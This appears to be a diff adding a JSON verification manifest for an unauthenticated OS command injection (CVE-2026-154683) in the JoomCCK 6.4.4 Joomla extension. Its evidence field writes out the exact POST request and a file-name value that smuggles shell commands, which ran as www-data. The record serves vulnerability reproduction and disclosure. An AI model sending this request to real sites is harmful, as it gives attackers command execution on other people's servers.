@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "JoomCCK",
+  "version": "6.4.4",
+  "image": {
+    "tag": "joomcck:6.4.4",
+    "digest": "sha256:f8d3efd034e04657eb0f4db1b55ac0435e7f8d3a01fec63beecdd330a0067eb4",
+    "role": "repro",
+    "tar_sha256": "559d21f37371073063b7e60bbfd75d6b236547f9cbeec40dfc5887d725270083",
+    "tar_bytes": 1455107584
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-154683",
+      "title": "JoomCCK 6.4.4 (Joomla extension) unauthenticated OS command injection via the Audio field conversion method (task=ajax.field_call func=onConvert)",
+      "verdict": "PASS",
+      "evidence": "unauth POST /index.php?option=com_joomcck&task=ajax.field_call&field_id=1&func=onConvert&field=audio with file[upload_name]=0_a\";echo <nonce>;id;#.mp3 executed as www-data: /logs/convertion_out.txt now contains the nonce and uid=33(www-data); benign-name control ran nothing and patched 6.4.5 answered '{\"success\":0,\"error\":\"You don\\'t have permission to access th' without executing",
+      "poc": "poc/cve-2026-154683.py",
+      "report": "REPORT-CVE-2026-154683.md",
+      "verified_on": "sha256:f8d3efd034e04657eb0f4db1b55ac0435e7f8d3a01fec63beecdd330a0067eb4",
+      "verified_at": "2026-12-22T19:53:49Z",
+      "nonce": "RV-f75fc149a09b08809cb6a965",
+      "pcap": "evidence/CVE-2026-154683.pcap",
+      "pcap_sha256": "0b8925c905bec3052b21cdc0ce5cca404b244a5f5854bb5c77da323a3b66af02",
+      "pcap_packets": 96
+    }
+  ]
+}
